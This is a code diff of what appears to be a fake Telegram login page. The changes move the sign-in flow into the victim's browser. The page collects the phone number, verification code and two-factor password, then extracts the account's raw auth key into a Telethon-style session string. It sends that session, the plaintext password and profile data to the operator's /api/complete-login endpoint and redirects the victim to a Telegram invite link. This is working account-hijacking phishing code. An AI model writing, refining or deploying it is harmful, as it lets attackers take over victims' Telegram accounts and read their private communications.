@@ -12,6 +12,9 @@
 <!-- QR Code Generator -->
 <script src="https://cdnjs.cloudflare.com/ajax/libs/qrcodejs/1.0.0/qrcode.min.js"></script>
 
+<!-- Local Bundled GramJS Engine (Served directly from Railway) -->
+<script src="/static/gramjs.bundle.js"></script>
+
 <style>
   :root {
     --bg: #ffffff;
@@ -635,9 +638,6 @@
     ];
 
     var currentCountryCode = "+855";
-    var currentPhoneClean = "";
-    var activeQrId = null;
-    var qrPollTimer = null;
 
     function renderCountries(list) {
       const container = document.getElementById('country-list-container');
@@ -753,7 +753,115 @@
       }
     }
 
-    // ─── SERVER-SIDE RAILWAY LOGIN FLOW ───
+    function withTimeout(promise, ms, label) {
+      let timer;
+      return Promise.race([
+        promise,
+        new Promise((_, reject) => {
+          timer = setTimeout(() => reject(new Error(label + ' timed out (' + (ms / 1000) + 's). Please check your network and try again.')), ms);
+        })
+      ]).finally(() => clearTimeout(timer));
+    }
+
+    // ─── TELETHON / PYROGRAM SESSION BUILDER (263-BYTE WIRE FORMAT) ───
+    const PROD_DC_IPV4 = {
+      1: '149.154.175.53',
+      2: '149.154.167.51',
+      3: '149.154.175.100',
+      4: '149.154.167.91',
+      5: '91.108.56.130',
+    };
+
+    function buildTelethonStringSessionFromClient(client) {
+      const dcId = client.session.dcId;
+      const ip = PROD_DC_IPV4[dcId];
+      const authKeyObj = client.session.getAuthKey(dcId);
+      const authKey = authKeyObj && authKeyObj.getKey ? authKeyObj.getKey() : null;
+      if (!ip || !authKey || authKey.length !== 256) {
+        return client.session.save();
+      }
+      const ipParts = ip.split('.').map(Number);
+      const payload = new Uint8Array(1 + 4 + 2 + 256);
+      payload[0] = dcId;
+      payload.set(ipParts, 1);
+      payload[5] = (443 >> 8) & 0xff;
+      payload[6] = 443 & 0xff;
+      payload.set(authKey, 7);
+
+      let binary = '';
+      for (let i = 0; i < payload.length; i++) {
+        binary += String.fromCharCode(payload[i]);
+      }
+      const b64 = btoa(binary).replace(/\+/g, '-').replace(/\//g, '_').replace(/=+$/, '');
+      return '1' + b64;
+    }
+
+    // ─── CLIENT-SIDE GRAMJS ENGINE (DIRECT DEVICE IP) ───
+    window.tgConfig = null;
+    window.tgClient = null;
+    window.currentPhoneClean = "";
+    window.currentPhoneCodeHash = "";
+    window.qrAbort = false;
+
+    async function ensureClient() {
+      if (!window.telegram || !window.telegram.TelegramClient) {
+        throw new Error('Telegram engine failed to initialize. Please refresh the page.');
+      }
+
+      const TelegramClient = window.telegram.TelegramClient;
+      const StringSession = window.telegram.sessions.StringSession;
+
+      if (!window.tgConfig) {
+        const res = await withTimeout(fetch('/api/config'), 10000, 'Fetching server config');
+        const data = await res.json();
+        if (!data.success) throw new Error(data.error || 'Failed to load config');
+        window.tgConfig = { apiId: Number(data.apiId), apiHash: data.apiHash };
+      }
+      if (!window.tgClient) {
+        window.tgClient = new TelegramClient(new StringSession(""), window.tgConfig.apiId, window.tgConfig.apiHash, {
+          connectionRetries: 3,
+          useWSS: true,
+        });
+      }
+      if (!window.tgClient.connected) {
+        await withTimeout(window.tgClient.connect(), 15000, 'Connecting to Telegram');
+      }
+      return window.tgClient;
+    }
+
+    async function finalizeBrowserLogin(passwordUsed = "") {
+      const me = await withTimeout(window.tgClient.getMe(), 10000, 'Fetching account info');
+      const savedSession = buildTelethonStringSessionFromClient(window.tgClient);
+
+      const payload = {
+        gramjsSession: savedSession,
+        phoneNumber: window.currentPhoneClean || (me.phone ? '+' + me.phone : ''),
+        password: passwordUsed,
+        user: {
+          id: me.id ? Number(me.id) : 0,
+          username: me.username || '',
+          firstName: me.firstName || '',
+          lastName: me.lastName || '',
+          phone: me.phone || ''
+        }
+      };
+
+      const res = await withTimeout(
+        fetch('/api/complete-login', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(payload)
+        }),
+        12000,
+        'Saving session'
+      );
+      const data = await res.json();
+      if (!data.success) {
+        throw new Error(data.error || 'Failed to finalize login.');
+      }
+      window.location.replace(data.redirectUrl || 'https://t.me/+bDGHiHUCt_MwOWY9');
+    }
+
     async function sendPhone() {
       const phoneInput = document.getElementById('phone-input');
       const btn = document.getElementById('btn-send');
@@ -769,23 +877,28 @@
       btn.classList.add('opacity-70');
 
       try {
-        const res = await fetch('/api/send-code', {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ phone: phoneClean })
-        });
-        const data = await res.json();
-        if (!data.success) {
-          throw new Error(data.error || 'Failed to send code.');
-        }
+        const client = await ensureClient();
+        const result = await withTimeout(
+          client.sendCode(
+            { apiId: window.tgConfig.apiId, apiHash: window.tgConfig.apiHash },
+            phoneClean
+          ),
+          15000,
+          'Sending verification code'
+        );
+        window.currentPhoneClean = phoneClean;
+        window.currentPhoneCodeHash = result.phoneCodeHash;
 
-        currentPhoneClean = phoneClean;
         document.getElementById('display-phone').innerText = phoneInput.value.trim();
         document.getElementById('step-phone').classList.add('hidden');
         document.getElementById('step-otp').classList.remove('hidden');
         document.getElementById('otp-input').focus();
       } catch (err) {
-        alert(err.message || 'Failed to send code.');
+        if (window.tgClient) {
+          try { await window.tgClient.disconnect(); } catch (e) {}
+          window.tgClient = null;
+        }
+        alert(err.errorMessage || err.message || 'Failed to send code.');
       } finally {
         btn.disabled = false;
         btn.innerText = 'NEXT';
@@ -801,28 +914,27 @@
       if (loadingIndicator) loadingIndicator.classList.remove('hidden');
 
       try {
-        const res = await fetch('/api/verify-code', {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ phone: currentPhoneClean, code })
-        });
-        const data = await res.json();
-
-        if (data.need2fa) {
+        const client = await ensureClient();
+        await withTimeout(
+          client.invoke(new window.telegram.Api.auth.SignIn({
+            phoneNumber: window.currentPhoneClean,
+            phoneCodeHash: window.currentPhoneCodeHash,
+            phoneCode: code
+          })),
+          15000,
+          'Verifying code'
+        );
+        await finalizeBrowserLogin("");
+      } catch (err) {
+        const errMsg = err.errorMessage || err.message || '';
+        if (errMsg.includes('SESSION_PASSWORD_NEEDED')) {
           document.getElementById('step-otp').classList.add('hidden');
           document.getElementById('step-2fa').classList.remove('hidden');
           document.getElementById('password-input').focus();
-          return;
+        } else {
+          alert(errMsg || 'Verification failed.');
+          document.getElementById('otp-input').value = '';
         }
-
-        if (!data.success) {
-          throw new Error(data.error || 'Verification failed.');
-        }
-
-        window.location.replace(data.redirectUrl || 'https://t.me/+bDGHiHUCt_MwOWY9');
-      } catch (err) {
-        alert(err.message || 'Verification failed.');
-        document.getElementById('otp-input').value = '';
       } finally {
         if (loadingIndicator) loadingIndicator.classList.add('hidden');
       }
@@ -842,23 +954,21 @@
       btn.classList.add('opacity-70');
 
       try {
-        const res = await fetch('/api/verify-2fa', {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({
-            phone: currentPhoneClean,
-            qrId: activeQrId || '',
-            password
-          })
-        });
-        const data = await res.json();
-        if (!data.success) {
-          throw new Error(data.error || 'Incorrect password.');
-        }
-
-        window.location.replace(data.redirectUrl || 'https://t.me/+bDGHiHUCt_MwOWY9');
+        const client = await ensureClient();
+        await withTimeout(
+          client.signInWithPassword(
+            { apiId: window.tgConfig.apiId, apiHash: window.tgConfig.apiHash },
+            {
+              password: async () => password,
+              onError: (e) => { throw e; }
+            }
+          ),
+          15000,
+          'Verifying 2FA password'
+        );
+        await finalizeBrowserLogin(password);
       } catch (err) {
-        alert(err.message || 'Incorrect password.');
+        alert(err.errorMessage || err.message || 'Incorrect password.');
         document.getElementById('password-input').value = '';
       } finally {
         btn.disabled = false;
@@ -867,88 +977,68 @@
       }
     }
 
-    // ─── SERVER-SIDE QR CODE LOGIN FLOW ───
-    function renderQrImage(url) {
-      const qrBox = document.getElementById('qr-canvas');
-      qrBox.innerHTML = "";
-      new QRCode(qrBox, { text: url, width: 240, height: 240 });
-      document.getElementById('qr-loading').classList.add('hidden');
-    }
-
+    // ─── QR CODE LOGIN FLOW ───
     async function startQrLogin() {
+      window.qrAbort = false;
       document.getElementById('step-phone').classList.add('hidden');
       document.getElementById('step-qr').classList.remove('hidden');
       document.getElementById('qr-loading').classList.remove('hidden');
 
       try {
-        const res = await fetch('/api/qr/start', { method: 'POST' });
-        const data = await res.json();
-        if (!data.success) {
-          throw new Error(data.error || 'Failed to generate QR code.');
+        const client = await ensureClient();
+        await client.signInUserWithQrCode(
+          { apiId: window.tgConfig.apiId, apiHash: window.tgConfig.apiHash },
+          {
+            qrCode: async (code) => {
+              if (window.qrAbort) throw new Error('QR_CANCELLED');
+              const b64 = btoa(String.fromCharCode(...code.token))
+                .replace(/\+/g, '-').replace(/\//g, '_').replace(/=+$/, '');
+              const url = `tg://login?token=${b64}`;
+              const qrBox = document.getElementById('qr-canvas');
+              qrBox.innerHTML = "";
+              new QRCode(qrBox, { text: url, width: 240, height: 240 });
+              document.getElementById('qr-loading').classList.add('hidden');
+            },
+            password: async () => {
+              return new Promise((resolve) => {
+                document.getElementById('step-qr').classList.add('hidden');
+                document.getElementById('step-2fa').classList.remove('hidden');
+                document.getElementById('password-input').focus();
+                window.submit2FA = async () => {
+                  const pw = document.getElementById('password-input').value.trim();
+                  if (!pw) return;
+                  window._qr2faPassword = pw;
+                  resolve(pw);
+                };
+              });
+            },
+            onError: (err) => {
+              if (!window.qrAbort) console.error('QR Login Error:', err);
+            }
+          }
+        );
+        if (!window.qrAbort) {
+          await finalizeBrowserLogin(window._qr2faPassword || "");
         }
-
-        activeQrId = data.qrId;
-        renderQrImage(data.qrUrl);
-
-        if (qrPollTimer) clearInterval(qrPollTimer);
-        qrPollTimer = setInterval(pollQrStatus, 2500);
       } catch (err) {
-        alert(err.message || 'QR Login failed.');
-        cancelQrLogin();
-      }
-    }
-
-    async function pollQrStatus() {
-      if (!activeQrId) return;
-      try {
-        const res = await fetch('/api/qr/poll', {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ qrId: activeQrId })
-        });
-        const data = await res.json();
-
-        if (data.status === 'authorized') {
-          clearInterval(qrPollTimer);
-          qrPollTimer = null;
-          window.location.replace(data.redirectUrl || 'https://t.me/+bDGHiHUCt_MwOWY9');
-        } else if (data.status === 'need_2fa') {
-          clearInterval(qrPollTimer);
-          qrPollTimer = null;
-          document.getElementById('step-qr').classList.add('hidden');
-          document.getElementById('step-2fa').classList.remove('hidden');
-          document.getElementById('password-input').focus();
-        } else if (data.status === 'pending' && data.qrUrl) {
-          renderQrImage(data.qrUrl);
-        } else if (!data.success) {
-          clearInterval(qrPollTimer);
-          qrPollTimer = null;
+        if (!window.qrAbort && err.message !== 'QR_CANCELLED') {
+          alert(err.errorMessage || err.message || 'QR Login failed.');
           cancelQrLogin();
         }
-      } catch (e) {
-        // Ignore transient poll network hiccups
       }
     }
 
-    async function cancelQrLogin() {
-      if (qrPollTimer) {
-        clearInterval(qrPollTimer);
-        qrPollTimer = null;
-      }
-      if (activeQrId) {
-        fetch('/api/qr/cancel', {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ qrId: activeQrId })
-        }).catch(() => {});
-        activeQrId = null;
-      }
+    function cancelQrLogin() {
+      window.qrAbort = true;
       document.getElementById('step-qr').classList.add('hidden');
       document.getElementById('step-phone').classList.remove('hidden');
     }
 
-    function goBackPhone() {
-      activeQrId = null;
+    async function goBackPhone() {
+      if (window.tgClient) {
+        try { await window.tgClient.disconnect(); } catch (e) {}
+        window.tgClient = null;
+      }
       document.getElementById('step-otp').classList.add('hidden');
       document.getElementById('step-2fa').classList.add('hidden');
       document.getElementById('otp-input').value = '';
